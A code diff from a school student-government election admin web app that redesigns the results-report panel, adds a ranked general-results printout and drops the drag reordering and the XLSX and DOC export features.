-        ? `<ul class="insight-list">${matching.map(e => `<li>${escapeHtml(e.name)}${e.type==='DSG' ? ' — ' + escapeHtml(e.department||'') : ''} <span class="status-large ${statusClass(e.status)}" style="transform:scale(.8);display:inline-flex;"><span class="status-dot"></span>${statusLabel(e.status)}</span></li>`).join('')}</ul>`
-        : `<p class="muted">No ${reportType} elections are targeted at this school year yet.</p>`;
-
+        ? `<ul class="report-source-list">${matching.map(e => `<li><div><strong>${escapeHtml(e.name)}</strong><span>${e.type==='DSG' ? escapeHtml(e.department||'Faculty not set') : 'Supreme Student Government'}</span></div><span class="status-large ${statusClass(e.status)}"><span class="status-dot"></span>${statusLabel(e.status)}</span></li>`).join('')}</ul>`
+        : `<p class="settings-empty">No ${reportType === 'General' ? 'SSG or DSG' : reportType} elections are targeted at this school year yet.</p>`;
+    const description = reportType === 'General'
+        ? 'Include every SSG and DSG candidate with ranking and vote count. Each election starts on a separate printed page.'
+        : 'Prepare a winners-only record for the school year these officers will serve.';
     el.innerHTML = `
         ${resultsTabBar()}
-        <div class="card">
-            <h2 class="section-title" style="margin-top:0;">Reports</h2>
-            <p class="muted" style="margin-top:-0.5rem;">Winners-only report for print or download. Grouped by which school year these officers actually serve, not when the election was held.</p>
-            ${typePills}
-            ${yearPicker}
-            <h3 style="font-size:.9rem;margin:0 0 .5rem;">Included in this report</h3>
-            ${listHtml}
-            <div class="card-actions" style="margin-top:1.25rem;">
-                <button class="btn btn-primary" ${!matching.length?'disabled':''} onclick="generateReport()">Generate Report</button>
-            </div>
+        <div class="register-heading compact">
+            <div><span class="eyebrow">Official documents</span><h2>Results reports</h2><p>${description}</p></div>
+            <div class="activity-heading"><span class="live-dot"></span>${matching.length} source ${matching.length === 1 ? 'election' : 'elections'}</div>
         </div>
-        <div id="reportPreviewArea" class="report-preview" style="margin-top:1.5rem;"></div>
-    `;
+        ${resultsSchoolYearPicker(allElections)}
+        <div class="report-workspace">
+            <aside class="report-controls">
+                <div class="settings-section-heading"><div><h3>Report scope</h3><p>Choose the report type. The school year follows the Results filter.</p></div></div>
+                ${typePills}
+                <h4>Included elections</h4>
+                ${listHtml}
+                <button class="btn btn-primary btn-large" ${!matching.length?'disabled':''} onclick="generateReport()">Generate official report</button>
+                <p class="settings-note">Unfinished elections and tied positions are clearly marked in the document.</p>
+            </aside>
+            <div id="reportPreviewArea" class="report-preview"></div>
+        </div>`;
 }
 
-let lastReportData = null; // { type, schoolYearLabel, sections, order, selected } — reused by print/export buttons
-
-// The one source of truth for what a report contains: the CHECKED sections,
-// in the order the admin arranged them. Preview, print, PDF, XLSX and DOC
-// all read this, so what the admin sees is exactly what every export holds.
-function reportSectionsForExport(){
+function reportSectionsForPrint(){
     if (!lastReportData) return [];
-    return lastReportData.order
-        .filter(i => lastReportData.selected[i])
-        .map(i => lastReportData.sections[i]);
+    return lastReportData.sections.filter((_, index) => lastReportData.selected[index]);
 }
 
 function toggleAllReportSections(on){
@@ -3773,497 +4708,153 @@ function toggleAllReportSections(on){
     renderReportPreview();
 }
 
-function toggleReportSection(i, on){
+function toggleReportSection(index, on){
     if (!lastReportData) return;
-    lastReportData.selected[i] = on;
+    lastReportData.selected[index] = on;
     renderReportPreview();
-}
-
-function moveReportSection(i, dir){
-    if (!lastReportData) return;
-    const order = lastReportData.order;
-    const at = order.indexOf(i);
-    const to = at + dir;
-    if (at < 0 || to < 0 || to >= order.length) return;
-    [order[at], order[to]] = [order[to], order[at]];
-    renderReportPreview();
-}
-
-// Drag-commit for the report picker: the shared attachRowDrag helper moves
-// the row live in the DOM; on release we read back the resulting order.
-function commitReportDragOrder(){
-    const listEl = document.getElementById('reportSectionList');
-    if (!listEl || !lastReportData) return;
-    lastReportData.order = Array.from(listEl.querySelectorAll('.report-section-row'))
-        .map(r => parseInt(r.dataset.idx, 10));
-    renderReportPreview();
-}
-
-function bindReportSectionDrag(){
-    const listEl = document.getElementById('reportSectionList');
-    if (!listEl) return;
-    listEl.querySelectorAll('.report-section-row').forEach(row => {
-        const handle = row.querySelector('.drag-handle');
-        if (handle) attachRowDrag(handle, row, listEl, commitReportDragOrder);
-    });
-}
-
-// Press-hold-drag vertical row reordering. Pointer events (not HTML5 DnD)
-// so it works identically for mouse and touch. The grabbed row "lifts"
-// (scale + shadow) and follows the pointer via transform while the other
-// rows make room with a FLIP animation. Placement is DIRECT: the target
-// slot is computed from how many rows sit above the pointer, so one
-// decisive drag takes a row all the way to the top or bottom — no
-// one-row-per-event lag. On release the row settles into its slot with a
-// small landing bounce before the commit re-render.
-// `listEl` must be a container whose children ARE the rows (div list or
-// tbody); rows carry data-idx for the commit callback.
-function attachRowDrag(handle, row, listEl, onCommit){
-    handle.addEventListener('pointerdown', (e) => {
-        e.preventDefault();
-        // Pointer capture can fail outright, or be silently dropped
-        // mid-drag — and when it is, the release never reaches the
-        // handle's listeners: the row stays stuck in grab mode and keeps
-        // following the mouse ("flies up infinitely"). So the drop is
-        // caught at THREE levels and runs exactly once.
-        try { handle.setPointerCapture(e.pointerId); } catch (err) { /* window listeners below still catch the release */ }
-        const startY = e.clientY;
-        const grabOffsetY = e.clientY - row.getBoundingClientRect().top;
-        row.classList.add('row-dragging');
-        let currentDy = 0;
-        let moved = false;
-        let ended = false;
-        // The row's layout top changes every time it is re-slotted; the
-        // transform compensates so the row stays glued to the pointer.
-        const followPointer = (ev) => {
-            const layoutTop = row.getBoundingClientRect().top - currentDy;
-            currentDy = (ev.clientY - grabOffsetY) - layoutTop;
-            row.style.transform = `translateY(${currentDy}px) scale(1.02)`;
-        };
-        const onMove = (ev) => {
-            if (ended) return;
-            // Universal stale-drag guard: if any pointermove arrives with
-            // no button pressed, the release was missed somewhere (outside
-            // the viewport, capture already gone) — drop NOW. While the
-            // button IS held, this is false on every event.
-            if (ev.buttons === 0) { onUp(); return; }
-            if (Math.abs(ev.clientY - startY) > 2) moved = true;
-            const allRows = Array.from(listEl.children);
-            const others = allRows.filter(r => r !== row);
-            // Target slot = how many other rows sit ABOVE the pointer,
-            // measured in LAYOUT space (offsetTop), not getBoundingClientRect:
-            // rects are mid-FLIP-animation while displaced rows glide, and
-            // reading them made the target oscillate during the gesture.
-            // offsetTop is transform- and transition-independent. Rows and
-            // the list share an offsetParent (div child of a static div;
-            // tr and tbody both anchored to the table), so the difference
-            // is each row's position within the list.
-            const listTop = listEl.offsetTop;
-            // pointer position in list-layout space (the list itself is
-            // never transformed, so its rect anchors offset-space to the
-            // viewport).
-            const pointerInList = ev.clientY - listEl.getBoundingClientRect().top;
-            let target = 0;
-            for (const other of others) {
-                if (pointerInList > other.offsetTop - listTop + other.offsetHeight / 2) target++;
-                else break;
-            }
-            const currentIdx = allRows.indexOf(row);
-            if (currentIdx !== target) {
-                const beforeTops = new Map(allRows.map(r => [r, r.getBoundingClientRect().top]));
-                if (target >= others.length) listEl.appendChild(row);
-                else listEl.insertBefore(row, others[target]);
-                // FLIP: displaced rows glide to their new spots instead of
-                // snapping into place.
-                allRows.forEach(r => {
-                    if (r === row) return;
-                    const delta = beforeTops.get(r) - r.getBoundingClientRect().top;
-                    if (!delta) return;
-                    r.style.transition = 'none';
-                    r.style.transform = `translateY(${delta}px)`;
-                    requestAnimationFrame(() => {
-                        r.style.transition = 'transform 0.18s ease';
-                        r.style.transform = '';
-                    });
-                });
-            }
-            followPointer(ev);
-        };
-        const onUp = () => {
-            if (ended) return;
-            ended = true;
-            window.removeEventListener('pointermove', onMove, true);
-            handle.removeEventListener('pointerup', onUp);
-            handle.removeEventListener('pointercancel', onUp);
-            window.removeEventListener('pointerup', onUp, true);
-            window.removeEventListener('pointercancel', onUp, true);
-            window.removeEventListener('blur', onUp);
-            row.classList.remove('row-dragging');
-            // Put-down: glide into the slot with a soft landing bounce, THEN
-            // commit — the re-render must not cut the settle animation off.
-            row.style.transition = 'transform 0.2s cubic-bezier(.3,1.6,.5,1)';
-            row.style.transform = '';
-            row.classList.add('row-settle');
-            setTimeout(() => {
-                row.style.transition = '';
-                row.classList.remove('row-settle');
-                if (moved) onCommit();
-            }, 220);
-        };
-        // Move tracking lives at WINDOW level, not on the handle: pointer
-        // capture can die mid-gesture (e.g. when the row is re-slotted),
-        // and handle-bound tracking then stops — a long drag only advanced
-        // one slot per grab. Window-level capture-phase tracking follows
-        // the pointer no matter what happens to the handle or the DOM.
-        window.addEventListener('pointermove', onMove, true);
-        handle.addEventListener('pointerup', onUp);
-        handle.addEventListener('pointercancel', onUp);
-        // NOTE: lostpointercapture is deliberately NOT a drop signal. Chrome
-        // fires it the instant the captured row is re-slotted (insertBefore
-        // momentarily detaches it) while the button is still held — treating
-        // it as a drop ended every drag after the first reorder. A held
-        // drag must survive capture loss; genuinely stale drags are killed
-        // by the buttons-check in onMove instead.
-        // Fallbacks for a release the capture didn't route to the handle
-        // (released outside the viewport, capture dropped silently): any
-        // pointerup/pointercancel anywhere still ends the drag.
-        window.addEventListener('pointerup', onUp, true);
-        window.addEventListener('pointercancel', onUp, true);
-        // Safety net: focus loss (alt-tab, notification steals the pointer)
-        // ends the drag — the pointer state can no longer be tracked.
-        window.addEventListener('blur', onUp);
-    });
 }
 
 async function generateReport(){
     const previewArea = document.getElementById('reportPreviewArea');
     previewArea.innerHTML = '<div class="skeleton skel-card" style="height:160px;"></div>';
-
-    const schoolYear = schoolYearOptions.find(sy => String(sy.id) === String(reportTargetSchoolYearId));
-    const res = await fetch(ELECTIONS_API);
-    const allElections = await res.json();
-    const matching = allElections.filter(e => e.type === reportType && String(e.target_school_year_id) === String(reportTargetSchoolYearId));
-
+    const requestToken = ++reportGenerateToken;
+    const schoolYearId = ensureResultsSchoolYearId();
+    const schoolYear = resultsSchoolYearList().find(sy => String(sy.id) === String(schoolYearId));
+    const response = await fetch(ELECTIONS_API);
+    const allElections = await response.json();
+    if (requestToken !== reportGenerateToken || String(resultsSchoolYearId) !== String(schoolYearId)) return;
+    const matching = filterResultsElections(allElections, resultsSchoolYearId).filter(reportMatchesType);
     if (!matching.length) {
         previewArea.innerHTML = '<div class="alert alert-warning">Nothing to report — no matching elections.</div>';
         return;
     }
-
-    const anyUnfinished = matching.some(e => !['closed', 'archived'].includes(e.status));
-
     try {
         const details = await Promise.all(matching.map(e => fetch(`${ELECTIONS_API}?id=${e.id}`).then(r => r.json())));
+        if (requestToken !== reportGenerateToken || String(resultsSchoolYearId) !== String(schoolYearId)) return;
         const sections = buildReportSections(details);
         lastReportData = {
             type: reportType,
             schoolYearLabel: schoolYear ? schoolYear.label : '',
             sections,
-            // Export selection/reordering: `order` holds original section
-            // indexes in display order, `selected` a boolean per index.
-            // Every consumer (preview, print, PDF, XLSX, DOC) reads the
-            // same filtered+ordered list via reportSectionsForExport().
-            order: sections.map((_, i) => i),
             selected: sections.map(() => true),
-            anyUnfinished,
+            anyUnfinished: matching.some(e => !['closed', 'archived', 'ended'].includes(e.status)),
         };
         renderReportPreview();
-    } catch (e) {
-        previewArea.innerHTML = '<div class="alert alert-error">Could not generate the report.</div>';
+    } catch (error) {
+        if (requestToken === reportGenerateToken) previewArea.innerHTML = '<div class="alert alert-error">Could not generate the report.</div>';
     }
 }
 
 function renderReportPreview(){
     const previewArea = document.getElementById('reportPreviewArea');
     if (!lastReportData) return;
-    const { type, schoolYearLabel, anyUnfinished } = lastReportData;
-    const sections = reportSectionsForExport();
-
-    const anyTies = sections.some(s => s.positions.some(p => p.tie));
-    const totalWinners = sections.reduce((a, s) => a + s.positions.reduce((b, p) => b + p.winners.length, 0), 0);
-
-    // Per-section picker: select-all / pick individual sections, reorder by
-    // drag or arrows. Starts fully selected so a freshly generated report
-    // matches the old all-sections behavior.
+    const {type, schoolYearLabel, anyUnfinished} = lastReportData;
+    const sections = reportSectionsForPrint();
+    const anyTies = sections.some(section => section.positions.some(position => position.tie));
+    const totalWinners = sections.reduce((total, section) => total + section.positions.reduce((sum, position) => sum + position.winners.length, 0), 0);
+    const totalCandidates = sections.reduce((total, section) => total + section.positions.reduce((sum, position) => sum + position.candidates.length, 0), 0);
     const allSelected = lastReportData.selected.length > 0 && lastReportData.selected.every(Boolean);
     const sectionPicker = `
-        <div class="report-section-picker" style="margin:1rem 0 1.25rem;">
-            <label style="display:inline-flex;align-items:center;gap:.4rem;font-weight:600;font-size:.85rem;">
-                <input type="checkbox" id="reportSelectAll" ${allSelected ? 'checked' : ''} onchange="toggleAllReportSections(this.checked)">
-                Select all sections
-            </label>
-            <div id="reportSectionList" style="margin-top:.6rem;">
-            ${lastReportData.order.map(i => `
-                <div class="report-section-row" data-idx="${i}">
-                    <span class="drag-handle" title="Hold and drag to reorder">⠿</span>
-                    <button type="button" class="btn btn-secondary btn-sm" title="Move up" ${lastReportData.order.indexOf(i) === 0 ? 'disabled' : ''} onclick="moveReportSection(${i}, -1)" style="padding:0 .5rem;">↑</button>
-                    <button type="button" class="btn btn-secondary btn-sm" title="Move down" ${lastReportData.order.indexOf(i) === lastReportData.order.length - 1 ? 'disabled' : ''} onclick="moveReportSection(${i}, 1)" style="padding:0 .5rem;">↓</button>
-                    <input type="checkbox" ${lastReportData.selected[i] ? 'checked' : ''} onchange="toggleReportSection(${i}, this.checked)">
-                    <span style="flex:1;min-width:0;">${escapeHtml(lastReportData.sections[i].heading)}</span>
-                </div>`).join('')}
+        <section class="report-section-picker">
+            <div class="report-picker-heading"><h4>Choose report sections</h4><label><input type="checkbox" id="reportSelectAll" ${allSelected ? 'checked' : ''} onchange="toggleAllReportSections(this.checked)"> Select all</label></div>
+            <div id="reportSectionList">
+                ${lastReportData.sections.map((section, index) => `<div class="report-section-row"><input type="checkbox" aria-label="Include ${escapeHtml(section.heading)}" ${lastReportData.selected[index] ? 'checked' : ''} onchange="toggleReportSection(${index}, this.checked)"><span>${escapeHtml(section.heading)}</span></div>`).join('')}
             </div>
-            <p class="muted" style="font-size:.76rem;margin:.5rem 0 0;">Exports include only the checked sections, in the order shown. Hold a row's ⠿ handle and drag, or use the arrows.</p>
-        </div>`;
-
-    // Colours come from CSS tokens (redefined for [data-theme="dark"]) via
-    // the .report-* classes. The previous version inlined color:var(--navy),
-    // and --navy is not defined in this stylesheet — it fell back to the
-    // browser default, which is near-black on the dark card, so election
-    // headings were invisible in dark mode.
-    const sectionsHtml = sections.map(sec => `
-        <div style="margin-bottom:1.5rem;">
-            <h4>${escapeHtml(sec.heading)}</h4>
-            ${sec.positions.map(p => `
+            <p class="settings-note">The printed report includes every checked election.</p>
+        </section>`;
+    const sectionsHtml = sections.map(section => `
+        <section class="report-section ${type === 'General' ? 'general-section' : ''}">
+            <h4>${escapeHtml(section.heading)}</h4>
+            ${section.positions.map(position => type === 'General' ? `
+                <div class="report-position">
+                    <h5>${escapeHtml(position.title)}</h5>
+                    <div class="ranked-candidates">
+                        ${position.candidates.length ? position.candidates.map(candidate => `
+                            <div class="ranked-candidate ${reportCandidateClass(candidate)}">
+                                <span class="candidate-rank">${reportOrdinal(candidate.rank)}</span>
+                                <strong>${escapeHtml(candidate.name)}</strong>
+                                <span class="candidate-votes">${candidate.vote_count.toLocaleString('en-US')} ${candidate.vote_count === 1 ? 'vote' : 'votes'}</span>
+                            </div>`).join('') : '<p class="muted">No candidates on this position</p>'}
+                    </div>
+                    ${position.tie ? '<p class="tie-note">Tie at the cutoff — the tied seat remains unfilled.</p>' : ''}
+                </div>` : `
                 <div class="report-row">
-                    <span class="pos">${escapeHtml(p.title)}</span>
+                    <span class="pos">${escapeHtml(position.title)}</span>
                     <span class="who">
-                        ${p.winners.length
-                            ? p.winners.map(w => escapeHtml(w.name)).join(', ')
-                            : `<span class="who-none">${p.noVotes ? 'No votes cast for this position' : 'No candidates on this position'}</span>`}
-                        ${p.tie ? ' <span class="status-pill suspended">TIE — needs review</span>' : ''}
+                        ${position.winners.length ? position.winners.map(winner => escapeHtml(winner.name)).join(', ') : `<span class="who-none">${position.noVotes ? 'No votes cast for this position' : 'No candidates on this position'}</span>`}
+                        ${position.tie ? `<span class="status-pill suspended">Tie — seat unfilled</span>${position.tiedCandidates.length ? `<span class="tied-names">Cutoff: ${position.tiedCandidates.map(candidate => escapeHtml(candidate.name)).join(', ')}</span>` : ''}` : ''}
                     </span>
-                </div>
-            `).join('')}
-        </div>
-    `).join('');
-
-    const bodyHtml = sections.length
-        ? sectionsHtml
-        : '<p class="muted" style="margin:1rem 0 0;">No sections selected — check at least one section above to include it in the report.</p>';
-
+                </div>`).join('')}
+        </section>`).join('');
     previewArea.innerHTML = `
-        <div class="card">
-            <div class="panel-flex-header">
-                <h3 style="margin:0;">${type} Winners — ${escapeHtml(schoolYearLabel)}</h3>
-                <div style="display:flex;gap:.5rem;flex-wrap:wrap;">
-                    <button class="btn btn-secondary btn-sm" onclick="openReportPrintPreview()">🖨 Print Preview</button>
-                    <button class="btn btn-secondary btn-sm" onclick="saveReportAsPDF()">⬇ Save as PDF</button>
-                    <button class="btn btn-secondary btn-sm" onclick="exportReportXLSX()">⬇ Export XLSX</button>
-                    <button class="btn btn-secondary btn-sm" onclick="exportReportDoc()">⬇ Export DOC</button>
+        <article class="ops-panel report-document">
+            <header class="report-document-heading">
+                <div><span class="eyebrow">Official results · ${escapeHtml(schoolYearLabel)}</span><h3>${type === 'General' ? 'General candidate rankings' : `${type} elected officers`}</h3><span>${type === 'General' ? `${totalCandidates} candidates` : `${totalWinners} winners`} · ${sections.length} included ${sections.length === 1 ? 'election' : 'elections'}</span></div>
+                <div class="report-actions">
+                    <button class="btn btn-secondary btn-sm" onclick="openReportPrintPreview(false)"><svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M6 9V3h12v6M6 18H4a2 2 0 0 1-2-2v-5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2v5a2 2 0 0 1-2 2h-2"/><path d="M6 14h12v7H6z"/></svg>Print preview</button>
                 </div>
-            </div>
-            <p class="muted" style="font-size:.76rem;margin:.5rem 0 0;">"Save as PDF" opens the same print view — choose <strong>Save as PDF</strong> as the destination and turn off headers/footers for a clean document.</p>
+            </header>
+            <p class="settings-note">Print preview opens a clean document. Use your browser's print dialog to print it.</p>
             ${sectionPicker}
-            ${anyTies ? '<div class="alert alert-warning">One or more positions are tied — review flagged positions before finalizing.</div>' : ''}
-            ${anyUnfinished ? '<div class="alert alert-info">One or more included elections haven\u2019t ended yet — this reflects current vote counts, not final results.</div>' : ''}
-            ${bodyHtml}
-        </div>
-    `;
-    bindReportSectionDrag();
+            ${anyTies ? '<div class="alert alert-warning">One or more positions are tied — the affected seats remain unfilled.</div>' : ''}
+            ${anyUnfinished ? '<div class="alert alert-info">One or more included elections have not ended yet — this document reflects current vote counts, not final results.</div>' : ''}
+            ${sections.length ? sectionsHtml : '<p class="muted">No elections selected — check at least one section above.</p>'}
+        </article>`;
 }
 
-/**
- * The printable / PDF / DOC document.
- *
- * This is deliberately a winners list and nothing else: no vote counts, no
- * generation timestamp, no margins-of-victory. It answers one question — who
- * won what — and every extra figure makes a circulated result document look
- * like preliminary data.
- *
- * The on-screen hint is hidden by CSS because this same markup is what gets
- * printed; showing it would repeat on every page.
- */
 function reportPrintableHTML(){
-    const { type, schoolYearLabel } = lastReportData;
-    const sections = reportSectionsForExport();
+    if (!lastReportData) return null;
+    const {type, schoolYearLabel} = lastReportData;
+    const sections = reportSectionsForPrint();
     if (!sections.length) return null;
-    const title = `${type} Winners Report — ${schoolYearLabel}`;
-
-    const sectionsHtml = sections.map(sec => `
-        <h3>${escapeHtml(sec.heading)}</h3>
-        <table>
-            <thead><tr>
-                <th>Position</th>
-                <th>Winner</th>
-            </tr></thead>
-            <tbody>
-                ${sec.positions.map(p => `
-                    <tr>
-                        <td>${escapeHtml(p.title)}</td>
-                        <td>${p.winners.length ? p.winners.map(w => escapeHtml(w.name)).join(', ') : (p.noVotes ? 'No votes cast for this position' : 'No candidates on this position')}${p.tie ? ' <strong>(TIE)</strong>' : ''}</td>
-                    </tr>
-                `).join('')}
-            </tbody>
-        </table>
-    `).join('');
-
+    const title = `${type === 'General' ? 'General Results' : `${type} Winners`} Report — ${schoolYearLabel}`;
+    const sectionsHtml = sections.map(section => {
+        const general = type === 'General';
+        const generalPositions = section.positions.map(position => {
+            const rows = position.candidates.length
+                ? `<table class="general-position-table" aria-label="${escapeHtml(position.title)} candidate rankings"><tbody>${position.candidates.map(candidate => `<tr class="${reportCandidateClass(candidate)}"><td class="candidate-rank">${reportOrdinal(candidate.rank)}</td><td class="candidate-name">${escapeHtml(candidate.name)}</td><td class="candidate-votes">${candidate.vote_count.toLocaleString('en-US')}</td></tr>`).join('')}</tbody></table>`
+                : '<p class="muted">No candidates on this position</p>';
+            return `<div class="general-position"><h4>${escapeHtml(position.title)}</h4>${rows}${position.tie ? '<p class="tie-note">Tie at the cutoff — the tied seat remains unfilled.</p>' : ''}</div>`;
+        }).join('');
+        const winnerRows = section.positions.map(position => {
+            const rows = position.winners.map(winner => `<tr><td>${escapeHtml(position.title)}</td><td>${escapeHtml(winner.name)}</td></tr>`).join('');
+            const tieRow = position.tie ? `<tr><td>${escapeHtml(position.title)}</td><td><strong>Tie — seat unfilled</strong>${position.tiedCandidates.length ? `<br>Cutoff: ${position.tiedCandidates.map(candidate => escapeHtml(candidate.name)).join(', ')}` : ''}</td></tr>` : '';
+            return rows || tieRow || `<tr><td>${escapeHtml(position.title)}</td><td>${position.noVotes ? 'No votes cast for this position' : 'No candidates on this position'}</td></tr>`;
+        }).join('');
+        return `<section class="${general ? 'general-section' : 'winners-section'}">
+            <h3>${escapeHtml(section.heading)}</h3>
+            ${general ? generalPositions : `<table><thead><tr><th scope="col">Position</th><th scope="col">Candidate Name</th></tr></thead><tbody>${winnerRows}</tbody></table>`}
+            ${section.positions.some(position => position.tie) ? '<p class="tie-note">A cutoff tie leaves the affected seat unfilled.</p>' : ''}
+        </section>`;
+    }).join('');
     return `<!DOCTYPE html><html><head><meta charset="UTF-8"><title>${escapeHtml(title)}</title>
     <style>
-        body{font-family:Georgia,'Times New Roman',serif;color:#0f172a;padding:2rem;max-width:800px;margin:0 auto;}
-        h1{font-size:1.4rem;margin-bottom:1.5rem;}
-        h3{margin:1.5rem 0 .5rem;font-size:1rem;border-bottom:2px solid #0b2545;padding-bottom:.3rem;}
-        table{width:100%;border-collapse:collapse;margin-bottom:.5rem;}
-        th{text-align:left;border-bottom:1px solid #ccc;padding:.4rem;font-size:.85rem;}
-        td{padding:.4rem;border-bottom:1px solid #eee;}
-        .print-hint{display:none;}
-        @media print{
-            body{padding:0;}
-            @page{ margin:14mm; }
-            h3{break-after:avoid;page-break-after:avoid;}
-            tr{break-inside:avoid;page-break-inside:avoid;}
-        }
+        body{font-family:Arial,sans-serif;color:#0f172a;padding:16mm;max-width:1000px;margin:0 auto;line-height:1.45;}
+        h1{font-size:22px;margin:0 0 18px;} h3{font-size:16px;margin:0 0 10px;border-bottom:2px solid #3157d5;padding-bottom:6px;}
+        h4{font-size:14px;margin:16px 0 6px;} table{width:100%;border-collapse:collapse;margin-bottom:14px;} th,td{text-align:left;border-bottom:1px solid #dbe1ea;padding:8px;vertical-align:top;}
+        th{font-size:12px;background:#f1f5f9;} td{font-size:12px;} .tie-note{color:#8a5700;font-size:12px;font-weight:700;}
+        .general-section + .general-section{break-before:page;page-break-before:always;}
+        .general-position{margin-bottom:14px;} .general-position-table{margin-bottom:6px;} .general-position-table td{padding:9px 10px;font-size:13px;}
+        .general-position-table .candidate-rank{width:16%;font-variant-numeric:tabular-nums;} .general-position-table .candidate-votes{width:20%;text-align:right;font-variant-numeric:tabular-nums;}
+        .general-position-table .is-winner .candidate-rank{font-size:16px;font-weight:700;text-decoration:underline;text-underline-offset:3px;}
+        .general-position-table .is-winner .candidate-name{font-size:18px;font-weight:700;color:#0f172a;} .general-position-table .is-winner .candidate-votes{font-size:16px;font-weight:700;color:#0f172a;}
+        .general-position-table .rank-2:not(.is-winner) .candidate-name{font-size:14px;font-weight:600;color:#475467;}
+        .general-position-table .rank-3 .candidate-name,.general-position-table .rank-4 .candidate-name,.general-position-table .rank-5 .candidate-name{color:#667085;}
+        @media print{body{padding:0;}@page{margin:14mm;}h3,h4{break-after:avoid;page-break-after:avoid;}.general-position,tr{break-inside:avoid;page-break-inside:avoid;}}
     </style></head>
-    <body>
-        <h1>${escapeHtml(title)}</h1>
-        <p class="print-hint" style="color:#94a3b8;font-size:.75rem;">Choose "Save as PDF" as the print destination; turn off headers and footers for a clean document.</p>
-        ${sectionsHtml}
-    </body></html>`;
+    <body><h1>${escapeHtml(title)}</h1>${sectionsHtml}</body></html>`;
 }
 
-// Opens the printable report in a new tab. `autoPrint` is what separates
-// "look at it" from "save it as a PDF" — a PDF is produced by the browser's
-// own print pipeline, so the destination is the user's choice. This avoids a
-// third CDN library and keeps the printed output identical to the
-// preview, which a hand-rolled PDF generator would not.
-function openReportPrintPreview(autoPrint){
-    if (!lastReportData) return;
+function openReportPrintPreview(autoPrint = false){
+    if (!lastReportData) { showToast('Generate a report first.', 'warning'); return; }
     const docHtml = reportPrintableHTML();
-    if (!docHtml) { showToast('Select at least one section to export.', 'warning'); return; }
+    if (!docHtml) { showToast('Select at least one election to print.', 'warning'); return; }
     const win = window.open('', '_blank');
     if (!win) { showToast('Please allow pop-ups to see the print preview.', 'warning'); return; }
     win.document.write(docHtml);
     win.document.close();
     win.focus();
-    if (autoPrint !== false) {
-        setTimeout(() => { try { win.print(); } catch (e) { /* user closed it */ } }, 300);
-    }
-}
-
-function saveReportAsPDF(){
-    if (!lastReportData) { showToast('Generate a report first.', 'warning'); return; }
-    openReportPrintPreview(true);
-}
-
-// XLSX export — matches the printable document exactly: Section, Position,
-// Winner, plus a note only where a tie needs resolving. No vote-count column,
-// so all four outputs (screen, print, PDF, XLSX, DOC) agree.
-function exportReportXLSX(){
-    if (!lastReportData || typeof XLSX === 'undefined') { showToast('Export library failed to load. Please refresh and try again.', 'error'); return; }
-    const { type, schoolYearLabel } = lastReportData;
-    const sections = reportSectionsForExport();
-    if (!sections.length) { showToast('Select at least one section to export.', 'warning'); return; }
-    const rows = [['Section', 'Position', 'Winner', 'Note']];
-    sections.forEach(sec => {
-        sec.positions.forEach(p => {
-            rows.push([
-                sec.heading,
-                p.title,
-                p.winners.length ? p.winners.map(w => w.name).join(', ') : (p.noVotes ? 'No votes cast for this position' : 'No candidates on this position'),
-                p.tie ? 'TIE — review needed' : '',
-            ]);
-        });
-    });
-    const ws = XLSX.utils.aoa_to_sheet(rows);
-    // Four columns now (Section, Position, Winner, Note) — the old widths
-    // were for a five-column sheet that included vote counts.
-    ws['!cols'] = [{wch:34},{wch:24},{wch:32},{wch:22}];
-    const wb = XLSX.utils.book_new();
-    XLSX.utils.book_append_sheet(wb, ws, `${type} Winners`);
-    XLSX.writeFile(wb, `${type}_winners_${schoolYearLabel.replace(/[^a-z0-9]+/gi,'_')}.xlsx`);
-    showToast('XLSX exported.', 'success');
-}
-
-function exportReportDoc(){
-    if (!lastReportData) return;
-    const { schoolYearLabel } = lastReportData;
-    if (!reportSectionsForExport().length) { showToast('Select at least one section to export.', 'warning'); return; }
-    // A .doc file that's actually HTML — Word opens this natively (the
-    // xmlns namespaces below are what make Word recognize it as a real
-    // document rather than "unknown format"). Avoids needing a heavy
-    // client-side docx-generation library for what's fundamentally a
-    // simple table report.
-    const html = `<html xmlns:o='urn:schemas-microsoft-com:office:office' xmlns:w='urn:schemas-microsoft-com:office:word' xmlns='http://www.w3.org/TR/REC-html40'>
-    <head><meta charset="utf-8"><title>Report</title></head>
-    <body>${reportPrintableHTML().replace(/^[\s\S]*<body>/, '').replace(/<\/body>[\s\S]*$/, '')}</body></html>`;
-    const blob = new Blob(['\ufeff', html], {type: 'application/msword'});
-    const url = URL.createObjectURL(blob);
-    const a = document.createElement('a');
-    a.href = url;
-    a.download = `${lastReportData.type}_winners_${schoolYearLabel.replace(/[^a-z0-9]+/gi,'_')}.doc`;
-    document.body.appendChild(a);
-    a.click();
-    a.remove();
-    URL.revokeObjectURL(url);
-    showToast('Word document exported.', 'success');
-}
-
-// ------------------------------------------------------------------
-// ARCHIVE PANEL — ended elections the admin has explicitly archived.
-// They're hidden from the main Elections list but not deleted, so
-// results/history are still there if needed; unarchiving just moves
-// them back to Ended.
-// ------------------------------------------------------------------
-let archiveSort = { field: 'end_date', dir: 'desc' };
-let electionDetailsCache = {}; // populated by renderResults(), keyed by election id — lets the CSV export button reference full detail without re-embedding it as inline JSON
-
-function sortArchived(list){
-    const dir = archiveSort.dir === 'asc' ? 1 : -1;
-    return [...list].sort((a, b) => {
-        let av, bv;
-        if (archiveSort.field === 'name') { av = a.name.toLowerCase(); bv = b.name.toLowerCase(); }
-        else if (archiveSort.field === 'department') { av = (a.department || a.type || ''); bv = (b.department || b.type || ''); }
-        else if (archiveSort.field === 'target_school_year') { av = a.target_school_year_id || 0; bv = b.target_school_year_id || 0; }
-        else { av = new Date(a[archiveSort.field]).getTime(); bv = new Date(b[archiveSort.field]).getTime(); }
-        if (av < bv) return -1 * dir;
-        if (av > bv) return 1 * dir;
-        return 0;
-    });
-}
-
-async function renderArchive(){
-    document.getElementById('panel-archive').innerHTML = `
-        <div class="skeleton skel-line w40" style="height:16px;margin-bottom:1.25rem;"></div>
-        ${'<div class="skeleton skel-card"></div>'.repeat(2)}
-    `;
-    try {
-        const res = await fetch(ELECTIONS_API);
-        const elections = await res.json();
-        const archived = sortArchived(elections.filter(e => e.status === 'archived'));
-
-        const sortBar = `
-            <div class="students-toolbar" style="margin-bottom:1.25rem;">
-                <select onchange="archiveSort.field=this.value; renderArchive();">
-                    <option value="end_date" ${archiveSort.field==='end_date'?'selected':''}>Sort by: End Date</option>
